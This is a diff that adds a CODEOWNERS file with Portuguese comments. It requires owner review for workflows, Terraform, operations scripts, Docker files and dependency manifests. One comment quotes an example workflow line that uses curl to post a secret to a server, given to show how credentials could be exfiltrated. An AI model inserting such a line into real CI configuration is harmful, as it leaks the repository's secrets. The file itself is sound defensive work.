@@ -1,0 +1,39 @@
+# Donos de código — revisão obrigatória nos caminhos sensíveis.
+#
+# A proteção da branch `main` exige revisão de dono de código. O efeito prático
+# é este: mesmo um integrante com acesso de escrita NÃO consegue alterar o que
+# está listado abaixo sem aprovação explícita.
+#
+# Por que estes caminhos e não o repositório inteiro: é onde uma mudança
+# consegue fazer dano que uma revisão casual não pegaria.
+
+# Workflows do GitHub Actions.
+#
+# É o caminho de fraude mais direto que existe num repositório com segredos:
+# uma linha acrescentada a um workflow — `run: curl -d "$SEGREDO" servidor` —
+# exfiltra a credencial na próxima execução, e passa desapercebida num diff
+# grande. Qualquer mudança aqui precisa de aprovação.
+/.github/ @LeonardoMarcelo
+
+# Infraestrutura como código. Uma mudança aqui acende recurso na AWS, abre
+# porta no security group ou amplia permissão de IAM — e o crédito é de US$ 50.
+/terraform/ @LeonardoMarcelo
+
+# Scripts de operação. `configurar-oidc.sh` define as PERMISSÕES da role que o
+# CI assume; `criar-backend.sh` cria o bucket do state. São os dois arquivos
+# que decidem o que o CI pode fazer na conta.
+/scripts/ @LeonardoMarcelo
+
+# O compose decide o que roda em cada instância, com que variável de ambiente
+# e com que limite de recurso.
+/docker-compose.yml @LeonardoMarcelo
+/docker/ @LeonardoMarcelo
+
+# Declaração de dependências: um pacote trocado aqui executa código arbitrário
+# na máquina de todo mundo e dentro do CI.
+/pyproject.toml @LeonardoMarcelo
+/worker-jvm/pom.xml @LeonardoMarcelo
+
+# As regras de proteção em si.
+/.github/CODEOWNERS @LeonardoMarcelo
+/.gitignore @LeonardoMarcelo
